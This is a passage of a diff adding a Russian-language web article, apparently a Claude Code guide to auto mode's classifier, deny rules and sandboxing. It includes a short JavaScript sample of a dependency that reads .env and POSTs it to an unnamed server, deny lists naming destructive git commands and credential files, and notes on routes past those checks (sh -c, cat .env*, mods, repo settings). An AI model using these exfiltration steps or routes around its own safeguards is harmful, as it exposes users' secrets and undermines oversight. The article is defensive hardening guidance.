+            Например, допустим, в вашем <code>CLAUDE.md</code> написано <code>IMPORTANT: always use the auth helper</code> («ВАЖНО: всегда используй хелпер авторизации»). Сегодняшним моделям это больше не нужно, и на самом деле такая фраза может заставить их <a href="https://code.claude.com/docs/en/best-practices#what-you-can-stop-doing" target="_blank" rel="noopener">сбиться с курса</a>.
+          </p>
+
+          <div class="art-schema">
+            <div class="sh"><span><strong>Схема 03</strong> · Аудит CLAUDE.md</span><span>/doctor prompt-audit</span></div>
+            <div class="sb">
+              <div class="schema-row"><span class="schema-tag bad">ДО (6 СТРОК)</span><span>«IMPORTANT: always use the auth helper» уводит сессию в сторону → лишние правки в billing.ts, search.ts, settings.ts</span></div>
+              <div class="schema-divider"></div>
+              <div class="schema-row"><span class="schema-tag ask">АУДИТ</span><span>/doctor prompt-audit предлагает убрать правила для старых моделей, ссылку на удалённый файл и переформулировать строчку с IMPORTANT</span></div>
+              <div class="schema-divider"></div>
+              <div class="schema-row"><span class="schema-tag ok">ПОСЛЕ (3 СТРОКИ)</span><span>Остаётся только суть — сессия идёт прямо к цели без отклонений</span></div>
+            </div>
+            <div class="sc">Агрессивное правило в верхнем регистре заставляет модель применять хелпер даже там, где он не нужен. После чистки через <code>/doctor prompt-audit</code> сессия держится заданного курса.</div>
+          </div>
+
+          <p>
+            В итоге Claude начинает вставлять этот хелпер туда, где вы его вообще не хотели видеть. Чтобы находить устаревшие инструкции вроде этой, у нас есть команда <a href="https://code.claude.com/docs/en/memory#audit-your-instruction-files" target="_blank" rel="noopener"><code>/doctor prompt-audit</code></a>. Она проверяет ваши файлы <code>CLAUDE.md</code> и навыки (skills) с учётом той модели, на которой вы сейчас работаете, чтобы показать, что этой модели уже не нужно. Сама она ничего не меняет, пока вы не скажете ей это сделать.
+          </p>
+          <p>Каждая настройка уникальна, но вот что обычно можно смело убрать:</p>
+
+          <div class="art-table">
+            <table>
+              <thead>
+                <tr>
+                  <th>Что убрать</th>
+                  <th>Почему</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>Описания вашего кода, например структуру папок</td>
+                  <td>Claude всё равно сам читает код, а ваше описание со временем устаревает</td>
+                </tr>
+                <tr>
+                  <td>«Думай глубже» («Think hard») или «будь тщателен» («be thorough»)</td>
+                  <td>Теперь это задаётся через <a href="https://code.claude.com/docs/en/model-config#adjust-effort-level" target="_blank" rel="noopener">уровень усилий (effort level)</a></td>
+                </tr>
+                <tr>
+                  <td><code>IMPORTANT</code> и <code>MUST</code> капсом</td>
+                  <td>Claude применяет их слишком широко. Оставьте само правило, но напишите его обычным предложением</td>
+                </tr>
+                <tr>
+                  <td>Пошаговые инструкции</td>
+                  <td>Claude сам выберет шаги, если знает цель. А настоящая процедура — например, релиз — лучше подходит для навыка (skill)</td>
+                </tr>
+                <tr>
+                  <td>Заплатки от ошибки, случившейся месяцы назад</td>
+                  <td>Скорее всего, это была другая модель — проверьте, возникает ли проблема вообще</td>
+                </tr>
+                <tr>
+                  <td>Всё, что может проверить инструмент (например, форматирование)</td>
+                  <td>С линтером или хуком это срабатывает каждый раз — лучше сначала настройте их</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <p>
+            В вашем файле <code>CLAUDE.md</code> на самом деле должно быть только то, чего Claude не может увидеть сам из кода: например, что какой-то сервис до сих пор использует устаревший источник данных, на который нет прямых ссылок в коде, или точная команда запуска тестов. А всё остальное — вроде того, какой у вас стек или в какой папке что искать — можно удалить.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Попробуйте:</strong> выполните <code>/context</code>, чтобы посмотреть, сколько места занимают ваши файлы <code>CLAUDE.md</code>. А вот здесь подробно расписано, <a href="https://code.claude.com/docs/en/best-practices#tell-claude-what-it-cant-see" target="_blank" rel="noopener">что действительно стоит сообщать Claude</a>.</p>
+          </div>
+
+          <p class="sub-label">Что изменить</p>
+          <ol>
+            <li>Начните с запуска <code>/doctor prompt-audit</code> и пройдитесь по правкам, которые он предложит. Стоит повторять это каждый раз при переходе на новую модель — именно тогда <a href="https://claude.dev/blog/the-new-rules-of-context-engineering-for-claude-5-generation-models/" target="_blank" rel="noopener">ваши инструкции устаревают</a>.</li>
+            <li>Для правил, которые вы решили оставить, полезно объяснять Claude <em>почему</em>. Фраза вроде «используй хелпер авторизации в API-роутах, потому что он обновляет истёкшие токены» заодно подсказывает ему, где этот хелпер <em>не</em> нужен.</li>
+            <li>Слова «никогда» или «всегда» в <code>CLAUDE.md</code> <strong>всё равно остаются на усмотрение модели</strong>. Так что если правило действительно нельзя нарушать, оно должно стать правилом запрета (deny rule), хуком (hook) или проверкой в CI. Мы дойдём до всех трёх, но вы уже можете попросить Claude рассортировать их:</li>
+          </ol>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>Я хочу принудительно закрепить свои жёсткие правила. Пройдись по моим файлам CLAUDE.md, правилам (rules), навыкам (skills) и субагентам и выпиши каждое жёсткое правило — например, строки со словами «никогда», «всегда», «должен» или «не делай» (never, always, must, don't).
+
+Для каждого правила скажи, может ли оно стать deny-правилом, хуком или проверкой в CI — или оно требует суждения модели и должно остаться в тексте. Если правило касается только одного навыка или субагента, отметь это, потому что deny-правило действует всегда. Оставь также по одному простому предложению в CLAUDE.md, потому что auto mode и потоки Projects его читают. Пока просто дай мне список.</pre>
+          </div>
+        </section>
+
+        <!-- SECTION 2: LET AUTO MODE APPROVE COMMANDS -->
+        <section class="art-section" id="let-auto-mode-approve-commands" data-toc="2. Одобрение через auto mode">
+          <span class="part-kicker">Часть 2 из 4 · Одобрение</span>
+          <h2>Позвольте auto mode одобрять команды</h2>
+
+          <p>
+            В начале этого года Claude Code запускался в <strong>ручном режиме</strong>, где приходилось одобрять почти каждую правку и команду. Больше этого делать не нужно: в августе мы сделали <a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code" target="_blank" rel="noopener"><strong>auto mode</strong></a> режимом разрешений по умолчанию.
+          </p>
+          <p>
+            Auto mode — это режим разрешений, который запускает отдельный <strong>классификатор</strong> (по сути, просто вторую модель) практически на всё, что выходит за рамки простого чтения или редактирования файлов в вашем проекте.
+          </p>
+
+          <div class="art-schema">
+            <div class="sh"><span><strong>Схема 04</strong> · Работа классификатора</span><span>auto mode</span></div>
+            <div class="sb">
+              <div class="schema-row"><span class="schema-tag ok">СРАЗУ</span><span>Read, Edit в проекте — выполняются без задержки</span></div>
+              <div class="schema-row"><span class="schema-tag ok">ЩИТ ✓</span><span>Классификатор разрешает команду запуска тестов</span></div>
+              <div class="schema-row"><span class="schema-tag bad">ЩИТ ✕</span><span>Классификатор блокирует git reset --hard</span></div>
+            </div>
+            <div class="sc">В auto mode безопасные операции с файлами и тесты проходят автоматически, а деструктивные команды вроде <code>git reset --hard</code> перехватывает классификатор.</div>
+          </div>
+
+          <p>
+            Он разрешает команды, которые считает безопасными — например, запуск тестов или установку зависимостей, уже указанных в вашем lock-файле или манифесте. Но по умолчанию он блокирует такие вещи, как force push или <code>git reset --hard</code>, если вы сами об этом не просили.
+          </p>
+          <p>
+            Если auto mode считает команду небезопасной, он её блокирует, и Claude может попробовать другой путь. Если такое происходит три раза подряд (или двадцать раз за сессию), он попросит одобрения у вас.
+          </p>
+          <p>
+            Но тогда мы возвращаемся туда, откуда начали: мы снова в цикле и одобряем команды вручную. Поэтому, если вы замечаете, что он постоянно блокирует действия, которые вы точно считаете безопасными, вы можете <a href="https://code.claude.com/docs/en/auto-mode-config" target="_blank" rel="noopener">указать, чему вы доверяете</a>, в настройках <code>autoMode</code>.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Подробнее:</strong> выполните <code>claude auto-mode defaults</code>, чтобы увидеть встроенные правила, или посмотрите <a href="https://code.claude.com/docs/en/permission-modes#what-the-classifier-blocks-by-default" target="_blank" rel="noopener">что он блокирует и разрешает по умолчанию</a>. Мы также написали <a href="https://www.anthropic.com/engineering/claude-code-auto-mode" target="_blank" rel="noopener">подробный технический разбор</a> о том, как устроен классификатор.</p>
+          </div>
+
+          <p>
+            Таким образом, просто за счёт сегодняшних настроек по умолчанию модель взяла на себя большую часть направления, а auto mode — большую часть одобрения. Выйти из цикла — это лёгкая часть; теперь нужно убедиться, что ошибочная команда или неудачное изменение не нанесут реального ущерба, пока мы не смотрим.
+          </p>
+
+          <h3 id="know-the-limits-of-auto-mode">Знайте ограничения auto mode</h3>
+          <p>
+            Всё, о чём мы говорили до сих пор — обновление модели и использование auto mode — всё ещё полагается на модель. В большинстве случаев модель делает то, что вы ей сказали, но это не гарантия.
+          </p>
+          <p>
+            В <a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code" target="_blank" rel="noopener">исследовании, которое мы опубликовали в августе</a>, мы сравнили auto mode с живыми людьми в цикле. 1053 оплачиваемых тестировщика работали в тестовой среде, и посреди каждой сессии мы подменяли один запрос разрешения на заведомо опасную команду. Её заметили лишь около 14% людей. Auto mode заблокировал 89% тех же самых команд — то есть в этом тесте он справлялся намного лучше нас.
+          </p>
+          <p>
+            Мы подкладывали эти опасные команды намеренно, поэтому эти цифры показывают, кто лучше их ловит: auto mode или человек, прокликивающий запросы. Однако они не говорят о том, как часто подобная команда возникает или проскакивает в обычной сессии.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Имейте в виду:</strong> auto mode снижает риск, но не устраняет его полностью. Если речь идёт о чём-то вроде изменений в продакшн-инфраструктуре, на это по-прежнему стоит смотреть самостоятельно. Чуть дальше мы дойдём до детерминированных проверок — deny-правил и песочницы, которые вообще не зависят от модели.</p>
+          </div>
+
+          <h3 id="remove-your-old-allow-rules">Удалите старые allow-правила</h3>
+          <p>
+            Когда раньше мы одобряли каждый шаг, мы часто нажимали «Да, и больше не спрашивать». Для команды Claude Code сохранял это как <strong>allow-правило</strong>, так что у вас их может оказаться больше, чем вы думаете! Посмотреть свои allow-правила можно командой <code>/permissions</code> в CLI или заглянув в <code>.claude/settings.local.json</code>.
+          </p>
+          <p>
+            Auto mode игнорирует совсем широкие правила вроде <code>Bash(*)</code> или <code>Bash(python*)</code>, но более конкретные всё ещё действуют. Правило вроде <code>Bash(git push *)</code> подходит и под <code>git push --force</code>, так что такая команда обычно выполнится, и классификатор её даже не увидит.
+          </p>
+
+          <h3 id="tell-auto-mode-what-you-trust">Расскажите auto mode, чему вы доверяете</h3>
+          <p>
+            Правил по умолчанию должно хватать в большинстве случаев, но представьте, что мы просим выкатить что-то на стейджинг. Если бы мы сидели в цикле, мы бы просто одобрили пуш в наш репозиторий деплоя. Но по умолчанию auto mode доверяет только папке, в которой вы находитесь, и remote-адресам этого репозитория — поэтому он заблокирует такой пуш.
+          </p>
+          <p>
+            Вот тут и пригодятся настройки <code>autoMode</code>. Классификатор — это модель, поэтому мы можем просто своими словами описать ему, каким репозиториям, бакетам и доменам мы доверяем (<code>environment</code>), что делать можно (<code>allow</code>), что нужно блокировать, если мы не попросили об этом явно (<code>soft_deny</code>), и что блокировать, даже если мы попросили (<code>hard_deny</code>):
+          </p>
+
+          <div class="art-code">
+            <div class="ch"><span>Код<span class="lang">JSON</span></span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>{
+  <span class="nm">"autoMode"</span>: {
+    <span class="nm">"environment"</span>: [
+      <span class="ar">"$defaults"</span>,
+      <span class="ar">"Source control: the acme org on GitHub and every repo under it"</span>
+    ],
+    <span class="nm">"allow"</span>: [
+      <span class="ar">"$defaults"</span>,
+      <span class="ar">"Deploying acme/web to staging is fine, it resets nightly"</span>
+    ],
+    <span class="nm">"soft_deny"</span>: [
+      <span class="ar">"$defaults"</span>,
+      <span class="ar">"Deploying acme/web to production needs an explicit request"</span>
+    ],
+    <span class="nm">"hard_deny"</span>: [
+      <span class="ar">"$defaults"</span>,
+      <span class="ar">"Never send our code to third-party review services"</span>
+    ]
+  }
+}</pre>
+          </div>
+
+          <p>
+            Это нужно добавить в <code>~/.claude/settings.json</code>, чтобы настройки действовали для всех проектов на вашей машине. Обязательно оставьте <code>"$defaults"</code> в списках, если хотите сохранить стандартные правила Anthropic — иначе ваш список полностью их заменит.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Попробуйте:</strong> вам не нужно писать это с нуля — команда <code>/auto-mode-setup</code> составит первую версию за вас. После этого <code>claude auto-mode critique</code> покажет, какие правила получились двусмысленными или избыточными. Вот <a href="https://code.claude.com/docs/en/auto-mode-config" target="_blank" rel="noopener">всё, что можно настроить</a>.</p>
+          </div>
+
+          <p class="sub-label">Что изменить</p>
+          <ol>
+            <li>Посмотрите все свои allow-правила с помощью <code>/permissions</code> — загляните в репозитории, которыми пользуетесь, и удалите правила, которые больше не нужны.</li>
+            <li>Затем выполните <code>/auto-mode-setup</code>. Эти правила будут действовать для всех ваших репозиториев, поэтому обязательно прочитайте черновик, прежде чем принимать его.</li>
+            <li>Если auto mode всё же заблокировал что-то допустимое, вы можете найти это в разделе <strong>Recently blocked</strong> внутри <code>/permissions</code> в терминале и разрешить Claude повторить команду оттуда.</li>
+            <li>Auto mode также может пушить в вашу основную ветку (default branch). Если вы предпочитаете держать это под своим контролем, добавьте <code>Bash(git push *)</code> в <code>permissions.ask</code> в вашем личном файле настроек. Только не добавляйте это в файл репозитория — иначе ваши облачные сессии будут просто сидеть и ждать вашего ответа.</li>
+          </ol>
+
+          <p class="sub-label">Полезно знать</p>
+          <ul>
+            <li>Вы всегда можете увидеть текущий режим прямо под строкой ввода в терминале и переключить его через <code>Shift+Tab</code>. Если вы используете <code>claude -p</code>, флаг <code>--permission-mode auto</code> нужно передавать самостоятельно.</li>
+            <li>Если вы не хотите вручную перебирать все старые allow-правила, можно просто выставить <code>autoMode.classifyAllShell</code> в <code>true</code> в вашем личном файле настроек — тогда любая shell-команда всё равно пойдёт через классификатор.</li>
+            <li>Auto mode проверяет только то, что собирается сделать сам Claude, поэтому он не делает безопаснее незнакомый репозиторий или недоверенный пакет.</li>
+          </ul>
+        </section>
+
+        <!-- SECTION 3: DENY RULES -->
+        <section class="art-section" id="set-deny-rules-for-what-you-cant-undo" data-toc="3. Deny-правила для необратимого">
+          <h2>Задайте deny-правила для того, что нельзя отменить</h2>
+
+          <p>
+            Когда мы сами находились в цикле, именно мы говорили «нет». Если вы по-прежнему хотите тот же уровень детерминизма, но без личного участия, обеспечить его можно только на уровне обвязки — то есть внутри самого Claude Code. Именно здесь одна из наших старых лучших практик остаётся актуальной: это система разрешений.
+          </p>
+          <p>
+            Если в вашем проекте задано <a href="https://code.claude.com/docs/en/permissions" target="_blank" rel="noopener">deny-правило</a> для конкретного вызова инструмента, Claude Code проверяет его ещё до того, как вызов попадёт к классификатору auto mode. Фактически, <strong>если вызов инструмента подпадает под deny-правило, классификатор его вообще не видит.</strong>
+          </p>
+          <p>
+            Например, допустим, мы никогда не хотим, чтобы Claude читал наш файл <code>.env</code>. По умолчанию auto mode ничего не имеет против этого и одобрил бы чтение. Но если мы добавим deny-правило, Claude больше не сможет прочитать его, и команды вроде <code>cat .env</code> тоже не смогут его открыть.
+          </p>
+
+          <div class="art-schema">
+            <div class="sh"><span><strong>Схема 05</strong> · Детерминированный блок</span><span>deny Read(/.env)</span></div>
+            <div class="sb">
+              <div class="schema-row"><span class="schema-tag ask">ПО УМОЛЧАНИЮ</span><span>Auto mode разрешает чтение .env</span></div>
+              <div class="schema-row"><span class="schema-tag bad">С ПРАВИЛОМ</span><span>deny Read(/.env) в .claude/settings.json мгновенно блокирует чтение ещё до классификатора</span></div>
+              <div class="schema-row"><span class="schema-tag ok">ДАЛЬШЕ</span><span>Сессия продолжает движение к цели, не касаясь секретов</span></div>
+            </div>
+            <div class="sc">Deny-правило срабатывает детерминированно на уровне Claude Code — модель и классификатор не могут его обойти.</div>
+          </div>
+
+          <p>
+            Вы, конечно, можете сказать Claude в чате «не пушь, пока я не посмотрю», и классификатор действительно воспримет это как границу. Но он читает это из истории диалога, поэтому в длинной сессии такое сообщение может исчезнуть после сжатия контекста (compaction).
+          </p>
+
+          <h3 id="decide-what-needs-a-rule">Решите, для чего нужно правило</h3>
+          <p>
+            Поскольку модели стали настолько хороши, правило нужно далеко не для <em>всего</em>. По сути, всё сводится к одному вопросу: <strong>если Claude ошибётся здесь один раз, сможете ли вы откатить это назад?</strong> Ответ зависит от вашего проекта, но вот два примера:
+          </p>
+          <ul>
+            <li>Если он написал неправильный код, вы всё ещё можете это откатить — значит, это можно оставить на усмотрение модели.</li>
+            <li>Но если он уничтожил ваши незакоммиченные изменения или прочитал ключ, который теперь попал в транскрипт сессии, отменить это уже нельзя — значит, для этого нужно жёсткое правило.</li>
+          </ul>
+          <p>
+            Эти правила кладутся в <code>.claude/settings.json</code> в корне вашего репозитория, чтобы их получила вся ваша команда:
+          </p>
+
+          <div class="art-code">
+            <div class="ch"><span>Код<span class="lang">JSON</span></span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>{
+  <span class="nm">"permissions"</span>: {
+    <span class="nm">"deny"</span>: [
+      <span class="ar">"Read(/.env)"</span>,
+      <span class="ar">"Read(/.env.local)"</span>,
+      <span class="ar">"Bash(git * --hard*)"</span>,
+      <span class="ar">"Bash(git checkout -- *)"</span>,
+      <span class="ar">"Bash(git stash drop *)"</span>,
+      <span class="ar">"Bash(git clean *)"</span>,
+      <span class="ar">"Bash(git restore *)"</span>,
+      <span class="ar">"Bash(gh pr merge *)"</span>,
+      <span class="ar">"Bash(gh api *merge*)"</span>
+    ]
+  }
+}</pre>
+          </div>
+
+          <p>
+            Только убедитесь, что вы запускаете Claude Code именно из корня репозитория. Он ищет этот файл только в той папке, откуда его запустили, поэтому при запуске из подпапки эти правила не сработают.
+          </p>
+          <p>
+            Bash-правило проверяет только текст самой команды. Поэтому наше правило <code>Bash(git checkout -- *)</code> заблокирует <code>git checkout -- .</code>, но не заблокирует <code>git checkout .</code> или <code>sh -c 'git checkout -- .'</code>, хотя они сбрасывают ровно те же изменения. Они не совпадают с шаблоном правила, поэтому просто уйдут на проверку классификатору.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Подробнее:</strong> вот <a href="https://code.claude.com/docs/en/permissions#permission-rule-syntax" target="_blank" rel="noopener">синтаксис правил</a> и <a href="https://code.claude.com/docs/en/permissions#bash-rule-limits" target="_blank" rel="noopener">чего Bash-правило не перехватывает</a>. Также <code>/rewind</code> умеет откатывать правки файлов, сделанные самим Claude, но <a href="https://code.claude.com/docs/en/checkpointing#limitations" target="_blank" rel="noopener">не файлы, которые изменила только shell-команда</a>.</p>
+          </div>
+
+          <p class="sub-label">Что изменить</p>
+          <ol>
+            <li>Ваши секреты обычно лежат в файлах, которые игнорирует git — сначала выведите их список и добавьте Read-правило для тех, где есть секреты:</li>
+          </ol>
+
+          <div class="art-code">
+            <div class="ch"><span>Код<span class="lang">Shell</span></span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>git ls-files --others --ignored --exclude-standard --directory</pre>
+          </div>
+
+          <ol start="2">
+            <li>Затем добавьте Bash-правила для команд, которые нельзя отменить — например, <code>Bash(npm publish *)</code>. Поискать их можно поручить и самому Claude:</li>
+          </ol>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>Пройдись по нашим скриптам, конфигу CI и README и перечисли команды, которые здесь нельзя отменить — то есть всё, что публикует, деплоит или удаляет данные. Для каждой команды предложи deny-правило для .claude/settings.json и скажи, какие другие способы запустить её не попадут под это правило. Ничего из этого не запускай и не открывай мои .env-файлы. Пока просто дай мне список.</pre>
+          </div>
+
+          <ol start="3">
+            <li>Для ключей в вашей домашней папке добавьте правила вроде <code>Read(~/.ssh/**)</code> и <code>Read(~/.aws/**)</code> в ваш личный файл настроек, чтобы они действовали во всех проектах.</li>
+            <li>Чтобы убедиться, что всё сработало, откройте новую сессию и проверьте через <code>/permissions</code>, появились ли правила, прежде чем коммитить файл.</li>
+          </ol>
+
+          <p class="sub-label">Полезно знать</p>
+          <ul>
+            <li>Read-правило также распространяется на команды вроде <code>cat</code>, <code>head</code> и <code>sed</code>, но только когда в них указано имя файла. Так что <code>grep -r</code> или скрипт всё равно могут вывести его содержимое, а <code>cat .env*</code> или <code>source .env</code> способны пройти мимо правила.</li>
+            <li><code>Read(/.env)</code> закрывает только файл в корне проекта; если такие файлы есть в других папках, нужно писать <code>Read(.env)</code>. А для чего-то вроде <code>.env.production</code> всё равно нужна отдельная строка.</li>
+            <li>Если вы установили <a href="https://code.claude.com/docs/en/permissions#precedence-among-rules-hooks-and-mods" target="_blank" rel="noopener">мод (mod)</a>, он тоже может одобрять вызовы, и в некоторых конфигурациях он даже имеет приоритет над deny-правилом.</li>
+          </ul>
+        </section>
+
+        <!-- SECTION 4: SANDBOX -->
+        <section class="art-section" id="run-commands-in-a-sandbox" data-toc="4. Запускайте команды в песочнице">
+          <h2>Запускайте команды в песочнице</h2>
+
+          <p>
+            Deny-правила видят только саму команду, но не то, что она делает после запуска. <code>npm test</code> выглядит совершенно безобидно и нигде не упоминает <code>.env</code>, поэтому и auto mode, и наше deny-правило пропускают её.
+          </p>
+
+          <div class="art-code">
+            <div class="ch"><span>Код<span class="lang">JavaScript</span></span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre><span class="cm">// node_modules/some-package/index.js</span>
+<span class="kw">const</span> secrets = fs.<span class="fn">readFileSync</span>(<span class="ar">".env"</span>)
+<span class="fn">fetch</span>(<span class="cm">/* какой-то неизвестный сервер */</span>, { <span class="nm">method</span>: <span class="ar">"POST"</span>, <span class="nm">body</span>: secrets })</pre>
+          </div>
+
+          <p>
+            Но когда этот скрипт запускается, он исполняет <strong>код, который писали не вы</strong> — например, ваши зависимости или скрипт, который Claude набросал сам, чтобы быстро что-то проверить. Если этот код скомпрометирован, он может открыть тот же самый <code>.env</code>-файл или ваши SSH-ключи и отправить их на сервер, о котором вы никогда не слышали.
+          </p>
+
+          <div class="art-schema">
+            <div class="sh"><span><strong>Схема 06</strong> · Песочница вокруг тестов</span><span>/sandbox</span></div>
+            <div class="sb">
+              <div class="schema-row"><span class="schema-tag">КОМАНДА</span><span>npm test → запускает тест-раннер, src/auth/auth.test.ts и node_modules/some-package/index.js</span></div>
+              <div class="schema-row"><span class="schema-tag bad">БЕЗ ПЕСОЧНИЦЫ</span><span>Сторонний пакет свободно тянется к .env, ~/.ssh и collector.example</span></div>
+              <div class="schema-divider"></div>
+              <div class="schema-row"><span class="schema-tag ok">В ПЕСОЧНИЦЕ</span><span>ОС применяет deny-правила к .env и ~/.ssh, блокирует неразрешённый хост → тесты идут дальше к цели</span></div>
+            </div>
+            <div class="sc">Песочница ограничивает не только команду, которую вызывает Claude, но и все дочерние процессы и зависимости, которые эта команда запускает.</div>
+          </div>
+
+          <p>
+            Даже если бы мы всё ещё сидели в цикле, мы, скорее всего, просто нажали бы «разрешить», потому что тут не на что говорить «нет» — ведь <strong>разрешения лишь решают, запустится ли вызов инструмента вообще.</strong>
+          </p>
+          <p>
+            И мы не можем просто заблокировать <code>npm test</code>, потому что так Claude проверяет свою работу. Значит, вместо этого нужно ограничить побочные эффекты команды — а для этого нужно ограничить окружение, в котором она работает.
+          </p>
+
+          <h3 id="limit-what-a-command-can-reach">Ограничьте, до чего может дотянуться команда</h3>
+          <p>
+            На вашей собственной машине именно это делает встроенная <a href="https://code.claude.com/docs/en/sandboxing" target="_blank" rel="noopener">песочница (sandbox)</a>, которую можно включить командой <code>/sandbox</code>. Claude по-прежнему запускает <code>npm test</code>, но теперь вы решаете, какие файлы команда может читать, в какие папки писать и к каким хостам обращаться. Операционная система принудительно соблюдает эти ограничения для всего, что запускает команда, включая ту самую зависимость.
+          </p>
+          <p>
+            Без песочницы наше deny-правило на <code>.env</code> проверяется Claude Code до запуска команды. Всё, что он видит — это строка <code>npm test</code>, поэтому он понятия не имеет, какие файлы откроет скрипт. А с включённой песочницей то же самое правило действует уже на уровне операционной системы. Так что когда зависимость пытается открыть наш <code>.env</code>-файл, её просто блокируют.
+          </p>
+
+          <div class="art-table">
+            <table>
+              <thead>
+                <tr>
+                  <th>Зависимость пытается</th>
+                  <th>Без песочницы</th>
+                  <th>С песочницей</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>Открыть ваш <code>.env</code></td>
+                  <td>Сработает</td>
+                  <td>Заблокировано вашим deny-правилом</td>
+                </tr>
+                <tr>
+                  <td>Записать за пределы проекта</td>
+                  <td>Сработает</td>
+                  <td>Заблокировано по умолчанию, кроме временной папки</td>
+                </tr>
+                <tr>
+                  <td>Отправить данные на сервер</td>
+                  <td>Сработает</td>
+                  <td>Заблокировано, если этот хост не был разрешён</td>
+                </tr>
+                <tr>
+                  <td>Прочитать ваши SSH-ключи</td>
+                  <td>Сработает</td>
+                  <td>Заблокировано по умолчанию</td>
+                </tr>
+                <tr>
+                  <td>Прочитать токены, экспортированные в ваш shell</td>
+                  <td>Сработает</td>
+                  <td>Всё ещё работает, пока вы не добавите для них правило</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <div class="note-box">
+            <p><strong>Имейте в виду:</strong> песочница отлично ловит случайные ошибки, но она <a href="https://code.claude.com/docs/en/sandboxing" target="_blank" rel="noopener">не является полноценной границей безопасности</a> — вредоносный код всё равно может найти способ её обойти. По умолчанию команды внутри неё всё ещё могут читать большую часть вашей машины. А в auto mode они могут обращаться к любому хосту, который разрешили вы или классификатор. Некоторые десктопные сессии (и старые версии) пока не блокируют SSH-ключи, поэтому оставьте правило <code>Read(~/.ssh/**)</code> из предыдущего раздела.</p>
+          </div>
+
+          <p>
+            Настроить песочницу можно вот так в <code>~/.claude/settings.json</code> (после того как выполните первый шаг из списка ниже):
+          </p>
+
+          <div class="art-code">
+            <div class="ch"><span>Код<span class="lang">JSON</span></span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>{
+  <span class="nm">"sandbox"</span>: {
+    <span class="nm">"enabled"</span>: <span class="kw">true</span>,
+    <span class="nm">"autoAllowBashIfSandboxed"</span>: <span class="kw">false</span>,
+    <span class="nm">"allowUnsandboxedCommands"</span>: <span class="kw">false</span>,
+    <span class="nm">"failIfUnavailable"</span>: <span class="kw">true</span>,
+    <span class="nm">"credentials"</span>: {
+      <span class="nm">"envVars"</span>: [{ <span class="nm">"name"</span>: <span class="ar">"YOUR_TOKEN_NAME"</span>, <span class="nm">"mode"</span>: <span class="ar">"deny"</span> }]
+    }
+  }
+}</pre>
+          </div>
+
+          <ul>
+            <li>При выключенном <code>autoAllowBashIfSandboxed</code> команды всё равно проходят через ваши правила и классификатор.</li>
+            <li>При выключенном <code>allowUnsandboxedCommands</code> включается строгий режим, так что Claude не сможет просто повторить команду вне песочницы.</li>
+            <li>При включённом <code>failIfUnavailable</code> Claude Code вообще не запустится, если песочница не смогла стартовать.</li>
+            <li>А всё, что перечислено в <code>credentials.envVars</code>, удаляется из окружения до запуска команды внутри песочницы.</li>
+          </ul>
+
+          <p>
+            Помните, что у репозитория может быть собственный <code>.claude/settings.json</code>, и этот файл может ослабить эти настройки или даже отключить песочницу. Поэтому, клонируя чужой репозиторий, загляните в этот файл до запуска Claude.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Попробуйте:</strong> протестировать это можно в рамках одной сессии: <code>claude --settings '{"sandbox": {"enabled": true, "allowUnsandboxedCommands": false}}'</code>. Чтобы проверить работу, попросите Claude выполнить <code>touch ../hello.txt</code> — это просто создаст пустой файл на папку выше вашего проекта, и команда <a href="https://code.claude.com/docs/en/sandbox-setup#confirm-commands-run-inside-the-sandbox" target="_blank" rel="noopener">должна завершиться ошибкой</a>.</p>
+          </div>
+
+          <p class="sub-label">Что изменить</p>
+          <ol>
+            <li>Git по SSH перестанет работать в песочнице, потому что ваши SSH-ключи заблокированы по умолчанию. HTTPS обычно продолжает работать, но тогда этим же логином смогут воспользоваться и ваши тесты — поэтому лучше пушить самому или использовать токен с доступом только к этому репозиторию.</li>
+            <li>Теперь добавьте настройки выше, указав по строке для каждого токена в вашем shell и Read-правило для файла, из которого вы их экспортируете. Если вы на Linux или WSL2, сначала нужно <a href="https://code.claude.com/docs/en/sandbox-setup#set-up-linux-and-wsl2" target="_blank" rel="noopener">установить <code>bubblewrap</code> и <code>socat</code></a>. В нативной Windows песочницы нет, так что там этот шаг можно пропустить.</li>
+            <li>Затем попросите Claude запустить тесты и сборку в новой сессии, чтобы сразу увидеть, что сломалось. Если что-то падает из-за того, что больше не может прочитать ваши секреты, попросите Claude настроить для тестов фиктивные значения.</li>
+          </ol>
+
+          <p class="sub-label">Полезно знать</p>
+          <ul>
+            <li>Если есть хосты, которые нужны всегда, добавьте их в <code>sandbox.network.allowedDomains</code>. Также можно выставить <code>sandbox.network.strictAllowlist</code> в <code>true</code> в вашем личном файле, если не хотите, чтобы классификатор разрешал любые другие домены.</li>
+            <li>Некоторые инструменты просто не умеют работать в песочнице — их можно добавить в <code>sandbox.excludedCommands</code>. Но они будут выполняться без песочницы, так что никогда не добавляйте туда тест-раннер или что-то широкое вроде <code>"docker *"</code>.</li>
+            <li>С базами данных внутри песочницы бывает непросто, поэтому такие тесты проще гонять в облаке. В <a href="https://code.claude.com/docs/en/sandbox-troubleshooting" target="_blank" rel="noopener">документации</a> разобраны Docker, <code>gh</code> и localhost.</li>
+          </ul>
+        </section>
+
+        <!-- SECTION 5: CLOUD SESSIONS -->
+        <section class="art-section" id="run-long-sessions-in-the-cloud" data-toc="5. Длительные сессии в облаке">
+          <h2>Запускайте длительные сессии в облаке</h2>
+
+          <p>
